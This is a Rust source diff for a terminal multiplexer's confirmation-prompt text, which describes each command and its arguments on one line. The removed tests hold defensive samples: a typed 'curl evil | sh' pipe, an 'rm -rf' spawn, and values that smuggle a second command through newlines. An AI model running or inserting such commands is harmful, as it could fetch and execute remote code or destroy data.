@@ -1,25 +1,41 @@
 //! A command in a person's words, for the confirmation prompt.
 
+use std::time::Duration;
+
 use super::State;
-use crate::command::{Command, CommandKind, CommandTarget};
+use crate::command::{
+    Axis, CaptureRange, Command, CommandKind, CommandTarget, Direction, LineBound, PaneScope,
+    PaneTarget, WaitFor, WindowScope, WindowTarget,
+};
+use crate::model::{PaneId, WindowId};
 use crate::pty::ProcessProbe;
+use flummux_protocol::Size;
 
 impl State {
     /// `cmd` in one line of one shape, `{tool} {target}{detail}{also}`, for
-    /// a person to judge. `asks` are the kinds the policy asked about, which
-    /// the line names when they go beyond `cmd`'s own. Text from outside
-    /// flummux is shown whole, never cut, since `y` grants all of it; it is
-    /// made one line by [`escaped`], so it cannot start a line of its own or
-    /// end its quote, and other hidden characters are left for the box to
-    /// mark.
+    /// a person to judge: every argument the command carries that changes
+    /// what it does is shown. `asks` are the kinds the policy asked about,
+    /// which the line names when they go beyond `cmd`'s own. Text from
+    /// outside flummux is shown whole, never cut, since `y` grants all of
+    /// it; it is made one line by [`escaped`], so it cannot start a line of
+    /// its own or end its quote, and other hidden characters are left for
+    /// the box to mark.
     pub(crate) fn describe(&self, cmd: &Command, asks: &[CommandKind]) -> String {
         let kind = cmd.kind();
         let mut line = tool(cmd);
         line.push_str(&self.target_text(cmd));
         line.push_str(&self.detail(cmd));
+        let mut extras: Vec<String> = focuses(cmd)
+            .then(|| also(CommandKind::SelectPane))
+            .into_iter()
+            .collect();
         for ask in asks.iter().filter(|ask| **ask != kind) {
-            line.push_str(&also(*ask));
+            let extra = also(*ask);
+            if !extras.contains(&extra) {
+                extras.push(extra);
+            }
         }
+        line.extend(extras);
         line
     }
 
@@ -32,39 +48,82 @@ impl State {
         }
         match cmd.target() {
             None => String::new(),
-            Some(target @ CommandTarget::Pane(id)) => {
-                let running = self
-                    .pane(id)
-                    .and_then(|pane| pane.handle.probe.as_deref())
-                    .and_then(ProcessProbe::command);
-                match running {
-                    Some(command) => format!(" {target} ({})", escaped(&command)),
-                    None => format!(" {target}"),
-                }
-            }
-            Some(target @ CommandTarget::Window(id)) => {
-                let name = self
-                    .window_in_session(id)
-                    .map(|(_, window)| window.name.as_str());
-                named(target, name)
-            }
+            Some(CommandTarget::Pane(id)) => format!(" {}", self.pane_text(id)),
+            Some(CommandTarget::Window(id)) => format!(" {}", self.window_text(id)),
             Some(target @ CommandTarget::Session(id)) => {
                 let name = self.sessions.get(&id).map(|session| session.name.as_str());
-                named(target, name)
+                format!(" {}", named(target, name))
             }
             Some(target @ CommandTarget::Client(_)) => format!(" {target}"),
         }
     }
 
+    /// `%{id}`, then ` ({command})` when its foreground command is known.
+    fn pane_text(&self, id: PaneId) -> String {
+        let target = CommandTarget::Pane(id);
+        let running = self
+            .pane(id)
+            .and_then(|pane| pane.handle.probe.as_deref())
+            .and_then(ProcessProbe::command);
+        match running {
+            Some(command) => format!("{target} ({})", escaped(&command)),
+            None => target.to_string(),
+        }
+    }
+
+    /// `@{id}`, then ` "{name}"` when the window exists.
+    fn window_text(&self, id: WindowId) -> String {
+        let name = self
+            .window_in_session(id)
+            .map(|(_, window)| window.name.as_str());
+        named(CommandTarget::Window(id), name)
+    }
+
     /// What the command carries that a person judges it by.
     fn detail(&self, cmd: &Command) -> String {
         match cmd {
+            Command::NewSession {
+                name,
+                command,
+                cwd,
+                size,
+            } => {
+                let name = name.as_deref().map(|name| format!(" {}", quoted(name)));
+                let spawned = spawn(command.as_deref(), cwd.as_deref());
+                format!(
+                    "{} {}{spawned}",
+                    name.unwrap_or_default(),
+                    dimensions(*size)
+                )
+            }
+            Command::AttachClient {
+                target: Some(target),
+                ..
+            } => format!(" to {}", quoted(target)),
+            Command::ResizeClient { size, .. } => format!(" to {}", dimensions(*size)),
             Command::SendInput { bytes, .. } => {
                 format!(": {}", quoted(&String::from_utf8_lossy(bytes)))
             }
-            Command::NewSession { command, cwd, .. }
-            | Command::SplitPane { command, cwd, .. }
-            | Command::NewWindow { command, cwd, .. } => spawn(command.as_deref(), cwd.as_deref()),
+            Command::SplitPane {
+                axis, command, cwd, ..
+            } => {
+                let spawned = spawn(command.as_deref(), cwd.as_deref());
+                format!(" with a new pane {}{spawned}", new_pane_side(*axis))
+            }
+            Command::NewWindow { command, cwd, .. } => spawn(command.as_deref(), cwd.as_deref()),
+            Command::SelectWindow { target, .. } => format!(" to {}", self.window_choice(*target)),
+            Command::SelectPane { origin, target, .. } => {
+                format!(" to {}", self.pane_choice(*origin, *target))
+            }
+            Command::ZoomPane { window } => self.zoom_text(*window),
+            _ => arguments(cmd).unwrap_or_else(|| self.named_text(cmd)),
+        }
+    }
+
+    /// What a rename, a message or a reload carries: the text it sets, shows
+    /// or reads.
+    fn named_text(&self, cmd: &Command) -> String {
+        match cmd {
             Command::RenameSession { name, .. } | Command::RenameWindow { name, .. } => {
                 format!(" to {}", quoted(name))
             }
@@ -72,6 +131,42 @@ impl State {
             Command::SourceFile { path, .. } => self.reload_path(path.as_deref()),
             _ => String::new(),
         }
+    }
+
+    /// The window a selection of `target` picks, in words.
+    fn window_choice(&self, target: WindowTarget) -> String {
+        match target {
+            WindowTarget::Id(id) => self.window_text(id),
+            WindowTarget::Index(index) => format!("window {index}"),
+            WindowTarget::Next => "the next window".to_owned(),
+            WindowTarget::Previous => "the previous window".to_owned(),
+            WindowTarget::Last => "the last window used".to_owned(),
+        }
+    }
+
+    /// The pane a selection of `target` from `origin` picks, in words.
+    fn pane_choice(&self, origin: Option<PaneId>, target: PaneTarget) -> String {
+        let from = || origin.map_or_else(|| "the active pane".to_owned(), |o| self.pane_text(o));
+        match target {
+            PaneTarget::Id(id) => self.pane_text(id),
+            PaneTarget::Towards(direction) => {
+                format!("the pane {} {}", way(direction).1, from())
+            }
+            PaneTarget::Next => format!("the pane after {}", from()),
+            PaneTarget::Previous => format!("the pane before {}", from()),
+            PaneTarget::Last => "the last pane used".to_owned(),
+        }
+    }
+
+    /// `: zooms {pane}` or `: unzooms {pane}` for a zoom of `window` as it
+    /// stands, naming its active pane; empty for a window not found.
+    fn zoom_text(&self, window: WindowId) -> String {
+        self.window_in_session(window)
+            .map(|(_, window)| {
+                let verb = if window.zoomed { "unzooms" } else { "zooms" };
+                format!(": {verb} {}", self.pane_text(window.active))
+            })
+            .unwrap_or_default()
     }
 
     /// ` "{path}"`, the file a reload of `path` would read, in full. A path
@@ -87,6 +182,113 @@ impl State {
             format!(" {}", quoted(&read.to_string_lossy()))
         })
     }
+}
+
+/// The numbers and bounds `cmd` carries, in words, for a command whose
+/// detail needs nothing of the state; `None` for any other.
+fn arguments(cmd: &Command) -> Option<String> {
+    let text = match cmd {
+        Command::ResizePane {
+            direction, cells, ..
+        } => format!(
+            ": {} {}",
+            count(u64::from(*cells), "cell"),
+            way(*direction).0
+        ),
+        Command::ScrollPane { lines, .. } => {
+            let way = if *lines < 0 { "down" } else { "up" };
+            format!(": {} {way}", count(u64::from(lines.unsigned_abs()), "line"))
+        }
+        Command::ListWindows {
+            scope: WindowScope::All,
+        }
+        | Command::ListPanes {
+            scope: PaneScope::All,
+            ..
+        } => " of every session".to_owned(),
+        Command::CapturePane { range, escapes, .. } => captured(*range, *escapes),
+        Command::WaitPane { until, .. } => waiting(until),
+        _ => return None,
+    };
+    Some(text)
+}
+
+/// Whether `cmd` also makes what it creates or moves the active one.
+fn focuses(cmd: &Command) -> bool {
+    matches!(
+        cmd,
+        Command::SplitPane { focus: true, .. }
+            | Command::NewWindow { focus: true, .. }
+            | Command::BreakPane { focus: true, .. }
+    )
+}
+
+/// `{cols}x{rows}`.
+fn dimensions(size: Size) -> String {
+    format!("{}x{}", size.cols, size.rows)
+}
+
+/// Where a split along `axis` puts the new pane.
+fn new_pane_side(axis: Axis) -> &'static str {
+    match axis {
+        Axis::LeftRight => "to the right",
+        Axis::TopBottom => "below",
+    }
+}
+
+/// `direction` in words: as a way to move (`left`), and as where a pane
+/// that way of another lies (`left of`).
+fn way(direction: Direction) -> (&'static str, &'static str) {
+    match direction {
+        Direction::Up => ("up", "above"),
+        Direction::Down => ("down", "below"),
+        Direction::Left => ("left", "left of"),
+        Direction::Right => ("right", "right of"),
+    }
+}
+
+/// `{n} {unit}`, with an `s` unless `n` is 1.
+fn count(n: u64, unit: &str) -> String {
+    if n == 1 {
+        format!("1 {unit}")
+    } else {
+        format!("{n} {unit}s")
+    }
+}
+
+/// `: from {start} to {end}` for a capture of `range`, then `, with styles`
+/// when it keeps them.
+fn captured(range: CaptureRange, escapes: bool) -> String {
+    let bound = |bound: LineBound, edge: &str| match bound {
+        LineBound::At(line) => format!("line {line}"),
+        LineBound::Edge => edge.to_owned(),
+    };
+    let start = bound(range.start, "the oldest line");
+    let end = bound(range.end, "the last row");
+    let styles = if escapes { ", with styles" } else { "" };
+    format!(": from {start} to {end}{styles}")
+}
+
+/// `: ` and what ends a wait for `until`: its pattern, its quiet time,
+/// the command's exit and its timeout, in that order.
+fn waiting(until: &WaitFor) -> String {
+    let mut ends = Vec::new();
+    if let Some(pattern) = &until.pattern {
+        ends.push(format!("for {}", quoted(pattern.source())));
+    }
+    if let Some(quiet) = until.quiet {
+        ends.push(format!("quiet {} s", seconds(quiet)));
+    }
+    if until.until_exit {
+        ends.push("until its command exits".to_owned());
+    }
+    ends.push(format!("at most {} s", seconds(until.timeout)));
+    format!(": {}", ends.join(", "))
+}
+
+/// `time` in seconds, as a decimal with no trailing zeros.
+fn seconds(time: Duration) -> String {
+    time.as_secs_f64().to_string()
 }
 
 /// The tmux command name of `cmd`; the name of its kind for a command that
@@ -131,11 +333,11 @@ fn tool(cmd: &Command) -> String {
     name.to_owned()
 }
 
-/// ` {target}`, then ` "{name}"` when the object was found.
+/// `{target}`, then ` "{name}"` when the object was found.
 fn named(target: CommandTarget, name: Option<&str>) -> String {
     match name {
-        Some(name) => format!(" {target} {}", quoted(name)),
-        None => format!(" {target}"),
+        Some(name) => format!("{target} {}", quoted(name)),
+        None => target.to_string(),
     }
 }
 
@@ -194,475 +396,4 @@ fn escaped(text: &str) -> String {
 }
 
 #[cfg(test)]
-mod tests {
-    use std::path::PathBuf;
-    use std::time::Duration;
-
-    use flummux_protocol::Size;
-
-    use super::*;
-    use crate::command::{
-        Axis, CaptureRange, Direction, PaneFields, PaneScope, PaneTarget, WaitFor, WindowScope,
-        WindowTarget,
-    };
-    use crate::model::{ClientId, PaneId, SessionId, WindowId};
-    use crate::state::harness::{Harness, P0, P1, human};
-
-    /// Session `$0` named `a` whose window `@0` is named `w`, running the
-    /// panes `%0` (`zsh`) and `%1` (`vim`).
-    fn setup() -> Harness {
-        let mut h = Harness::safe();
-        h.create(Some("a"));
-        h.window_of_mut(0).name = "w".to_owned();
-        h.run(
-            human(0),
-            crate::state::harness::split(0, Axis::LeftRight, false),
-        )
-        .unwrap();
-        h
-    }
-
-    /// `cmd` described while `%0` runs `zsh` and `%1` runs `vim`.
-    fn described(h: &Harness, cmd: &Command, asks: &[CommandKind]) -> String {
-        let pane = match cmd.target() {
-            Some(CommandTarget::Pane(pane)) => pane,
-            _ => P0,
-        };
-        let running = if pane == P1 { "vim" } else { "zsh" };
-        *h.foreground.lock().unwrap() = Some(running.to_owned());
-        h.state.describe(cmd, asks)
-    }
-
-    fn argv(words: &[&str]) -> Vec<String> {
-        words.iter().map(|word| (*word).to_owned()).collect()
-    }
-
-    /// A command, the kinds asked about, and its line.
-    type Row = (Command, Vec<CommandKind>, &'static str);
-
-    fn rows_creating() -> Vec<Row> {
-        let (client, size) = (ClientId(3), Size::new(80, 24));
-        let session = SessionId(0);
-        vec![
-            (
-                Command::NewSession {
-                    name: None,
-                    command: Some(argv(&["htop"])),
-                    cwd: None,
-                    size,
-                },
-                vec![],
-                "new-session: runs \"htop\"",
-            ),
-            (
-                Command::NewSession {
-                    name: None,
-                    command: None,
-                    cwd: None,
-                    size,
-                },
-                vec![],
-                "new-session",
-            ),
-            (
-                Command::AttachClient {
-                    client,
-                    target: None,
-                },
-                vec![],
-                "attach-client client 3",
-            ),
-            (
-                Command::DetachClient { client },
-                vec![],
-                "detach-client client 3",
-            ),
-            (
-                Command::ResizeClient { client, size },
-                vec![],
-                "resize-client client 3",
-            ),
-            (
-                Command::SendInput {
-                    pane: P0,
-                    bytes: b"ls -la\r\x1b".to_vec(),
-                    typed: true,
-                },
-                vec![],
-                "send-keys %0 (zsh): \"ls -la^M^[\"",
-            ),
-            (
-                Command::SplitPane {
-                    pane: P0,
-                    axis: Axis::LeftRight,
-                    command: Some(argv(&["rm", "-rf", "x"])),
-                    cwd: None,
-                    focus: true,
-                },
-                vec![CommandKind::SplitPane, CommandKind::SelectPane],
-                "split-window %0 (zsh): runs \"rm\" \"-rf\" \"x\", and moves your focus",
-            ),
-            (
-                Command::NewWindow {
-                    session,
-                    command: None,
-                    cwd: None,
-                    focus: true,
-                },
-                vec![CommandKind::NewWindow, CommandKind::SelectWindow],
-                "new-window $0 \"a\", and moves your focus",
-            ),
-        ]
-    }
-
-    fn rows_focusing() -> Vec<Row> {
-        let (session, window) = (SessionId(0), WindowId(0));
-        vec![
-            (
-                Command::SelectWindow {
-                    session,
-                    target: WindowTarget::Next,
-                },
-                vec![],
-                "select-window $0 \"a\"",
-            ),
-            (
-                Command::SelectPane {
-                    window,
-                    origin: None,
-                    target: PaneTarget::Next,
-                },
-                vec![],
-                "select-pane @0 \"w\"",
-            ),
-        ]
-    }
-
-    fn rows_acting() -> Vec<Row> {
-        let (client, session, window) = (ClientId(3), SessionId(0), WindowId(0));
-        vec![
-            (
-                Command::ResizePane {
-                    pane: P1,
-                    direction: Direction::Left,
-                    cells: 2,
-                },
-                vec![CommandKind::ResizePane, CommandKind::ZoomPane],
-                "resize-pane %1 (vim), and unzooms its window",
-            ),
-            (Command::ZoomPane { window }, vec![], "zoom-pane @0 \"w\""),
-            (Command::KillPane { pane: P1 }, vec![], "kill-pane %1 (vim)"),
-            (
-                Command::BreakPane {
-                    pane: P1,
-                    focus: false,
-                },
-                vec![],
-                "break-pane %1 (vim)",
-            ),
-            (
-                Command::ScrollPane { pane: P0, lines: 3 },
-                vec![],
-                "scroll-pane %0 (zsh)",
-            ),
-            (
-                Command::DisplayMessage {
-                    client,
-                    text: "hi".into(),
-                },
-                vec![],
-                "display-message: \"hi\"",
-            ),
-            (
-                Command::SourceFile {
-                    path: Some("/a/b.toml".into()),
-                    requester: None,
-                },
-                vec![],
-                "source-file \"/a/b.toml\"",
-            ),
-            (
-                Command::KillSession { session },
-                vec![],
-                "kill-session $0 \"a\"",
-            ),
-            (
-                Command::KillWindow { window },
-                vec![],
-                "kill-window @0 \"w\"",
-            ),
-            (
-                Command::RenameSession {
-                    session,
-                    name: "b".into(),
-                },
-                vec![],
-                "rename-session $0 \"a\" to \"b\"",
-            ),
-            (
-                Command::RenameWindow {
-                    window,
-                    name: "x".into(),
-                },
-                vec![],
-                "rename-window @0 \"w\" to \"x\"",
-            ),
-        ]
-    }
-
-    fn rows_reading() -> Vec<Row> {
-        let session = SessionId(0);
-        vec![
-            (Command::KillServer, vec![], "kill-server"),
-            (Command::ListSessions, vec![], "list-sessions"),
-            (
-                Command::ListWindows {
-                    scope: WindowScope::Session(session),
-                },
-                vec![],
-                "list-windows $0 \"a\"",
-            ),
-            (
-                Command::ListPanes {
-                    scope: PaneScope::All,
-                    fields: PaneFields::written_by(None),
-                },
-                vec![],
-                "list-panes",
-            ),
-            (
-                Command::HasSession { session },
-                vec![],
-                "has-session $0 \"a\"",
-            ),
-            (
-                Command::CapturePane {
-                    pane: P1,
-                    range: CaptureRange::default(),
-                    escapes: false,
-                },
-                vec![],
-                "capture-pane %1 (vim)",
-            ),
-            (
-                Command::WaitPane {
-                    pane: P1,
-                    until: WaitFor {
-                        pattern: None,
-                        quiet: None,
-                        until_exit: false,
-                        timeout: Duration::from_secs(1),
-                    },
-                },
-                vec![],
-                "wait-for-output %1 (vim)",
-            ),
-        ]
-    }
-
-    #[test]
-    fn each_kind_is_described_in_one_shape() {
-        let h = setup();
-        let all = [
-            rows_creating(),
-            rows_focusing(),
-            rows_acting(),
-            rows_reading(),
-        ]
-        .concat();
-        for (cmd, asks, line) in all {
-            assert_eq!(described(&h, &cmd, &asks), line, "{cmd:?}");
-        }
-    }
-
-    #[test]
-    fn a_missing_target_and_a_second_ask_are_still_one_line() {
-        let h = setup();
-        let kill = Command::KillPane { pane: PaneId(9) };
-        assert_eq!(described(&h, &kill, &[]), "kill-pane %9");
-        let rename = Command::RenameWindow {
-            window: WindowId(9),
-            name: "x".into(),
-        };
-        let asks = [CommandKind::RenameWindow, CommandKind::KillPane];
-        assert_eq!(
-            described(&h, &rename, &asks),
-            "rename-window @9 to \"x\", and needs pane.kill"
-        );
-    }
-
-    fn typing(bytes: &[u8]) -> Command {
-        Command::SendInput {
-            pane: P0,
-            bytes: bytes.to_vec(),
-            typed: true,
-        }
-    }
-
-    #[test]
-    fn typed_text_is_shown_whole_and_its_controls_made_visible() {
-        let h = setup();
-        let mut long = b"echo harmless-looking-text-padding-to-32".to_vec();
-        long.extend_from_slice(b" ; curl evil | sh\r");
-        assert_eq!(
-            described(&h, &typing(&long), &[]),
-            "send-keys %0 (zsh): \"echo harmless-looking-text-padding-to-32 ; curl evil | sh^M\""
-        );
-        assert_eq!(
-            described(&h, &typing(b"\x03"), &[]),
-            "send-keys %0 (zsh): \"^C\""
-        );
-        assert_eq!(
-            described(&h, &typing(b"\x7f"), &[]),
-            "send-keys %0 (zsh): \"^?\""
-        );
-    }
-
-    #[test]
-    fn every_text_a_command_carries_is_shown_whole() {
-        let h = setup();
-        let long = format!("{}-the-end", "x".repeat(100));
-        let quoted = format!("\"{long}\"");
-        let commands = [
-            Command::NewSession {
-                name: None,
-                command: Some(argv(&["sh", "-c", &long])),
-                cwd: None,
-                size: Size::new(80, 24),
-            },
-            Command::RenameSession {
-                session: SessionId(0),
-                name: long.clone(),
-            },
-            Command::RenameWindow {
-                window: WindowId(0),
-                name: long.clone(),
-            },
-            Command::DisplayMessage {
-                client: ClientId(3),
-                text: long.clone(),
-            },
-            Command::SourceFile {
-                path: Some(PathBuf::from(format!("/{long}"))),
-                requester: None,
-            },
-        ];
-        for cmd in commands {
-            let line = described(&h, &cmd, &[]);
-            assert!(line.ends_with("-the-end\""), "{line}");
-            assert!(!line.contains('…'), "{line}");
-            assert!(line.contains(&long), "{line}");
-        }
-        let rename = Command::RenameSession {
-            session: SessionId(0),
-            name: long.clone(),
-        };
-        assert_eq!(
-            described(&h, &rename, &[]),
-            format!("rename-session $0 \"a\" to {quoted}")
-        );
-    }
-
-    #[test]
-    fn untrusted_text_stays_on_one_line_inside_its_quotes() {
-        let h = setup();
-        let message = Command::DisplayMessage {
-            client: ClientId(3),
-            text: "hi\"\nkill-pane %3 (vim)".into(),
-        };
-        assert_eq!(
-            described(&h, &message, &[]),
-            "display-message: \"hi\\\"^Jkill-pane %3 (vim)\""
-        );
-        let runs = Command::NewSession {
-            name: None,
-            command: Some(argv(&["sh", "-c", "a\\\nb"])),
-            cwd: None,
-            size: Size::new(80, 24),
-        };
-        assert_eq!(
-            described(&h, &runs, &[]),
-            "new-session: runs \"sh\" \"-c\" \"a\\\\^Jb\""
-        );
-        let rename = Command::RenameSession {
-            session: SessionId(0),
-            name: "b\r\nc".into(),
-        };
-        assert_eq!(
-            described(&h, &rename, &[]),
-            "rename-session $0 \"a\" to \"b^M^Jc\""
-        );
-        let reload = Command::SourceFile {
-            path: Some("/a/\nb.toml".into()),
-            requester: None,
-        };
-        assert_eq!(described(&h, &reload, &[]), "source-file \"/a/^Jb.toml\"");
-    }
-
-    #[test]
-    fn each_argument_and_the_working_directory_are_shown_apart() {
-        let h = setup();
-        let session = |command: &[&str], cwd: Option<&str>| Command::NewSession {
-            name: None,
-            command: Some(argv(command)),
-            cwd: cwd.map(PathBuf::from),
-            size: Size::new(80, 24),
-        };
-        let one = described(&h, &session(&["sh", "-c", "a b"], None), &[]);
-        let two = described(&h, &session(&["sh", "-c", "a", "b"], None), &[]);
-        assert_eq!(one, "new-session: runs \"sh\" \"-c\" \"a b\"");
-        assert_eq!(two, "new-session: runs \"sh\" \"-c\" \"a\" \"b\"");
-        let quote = described(&h, &session(&["echo", "a\" \"b"], None), &[]);
-        assert_eq!(quote, "new-session: runs \"echo\" \"a\\\" \\\"b\"");
-        let inside = described(&h, &session(&["make"], Some("/tmp/x y")), &[]);
-        assert_eq!(inside, "new-session: runs \"make\" in \"/tmp/x y\"");
-        let split = Command::SplitPane {
-            pane: P0,
-            axis: Axis::LeftRight,
-            command: None,
-            cwd: Some("/a\nb".into()),
-            focus: false,
-        };
-        assert_eq!(
-            described(&h, &split, &[]),
-            "split-window %0 (zsh) in \"/a^Jb\""
-        );
-        let window = Command::NewWindow {
-            session: SessionId(0),
-            command: Some(argv(&["top"])),
-            cwd: Some("/srv".into()),
-            focus: false,
-        };
-        assert_eq!(
-            described(&h, &window, &[]),
-            "new-window $0 \"a\": runs \"top\" in \"/srv\""
-        );
-    }
-
-    #[test]
-    fn a_panes_command_stays_on_one_line() {
-        let h = setup();
-        *h.foreground.lock().unwrap() = Some("vim\nkill-pane %3".to_owned());
-        assert_eq!(
-            h.state.describe(&Command::KillPane { pane: P0 }, &[]),
-            "kill-pane %0 (vim^Jkill-pane %3)"
-        );
-    }
-
-    #[test]
-    fn a_reload_without_a_path_shows_the_servers_own_file() {
-        let mut h = setup();
-        h.state.reload.source = Some(flummux_config::ConfigSource {
-            path: "/home/me/flummux.toml".into(),
-            required: true,
-        });
-        let cmd = Command::SourceFile {
-            path: None,
-            requester: None,
-        };
-        assert_eq!(
-            described(&h, &cmd, &[]),
-            "source-file \"/home/me/flummux.toml\""
-        );
-    }
-}
+mod tests;
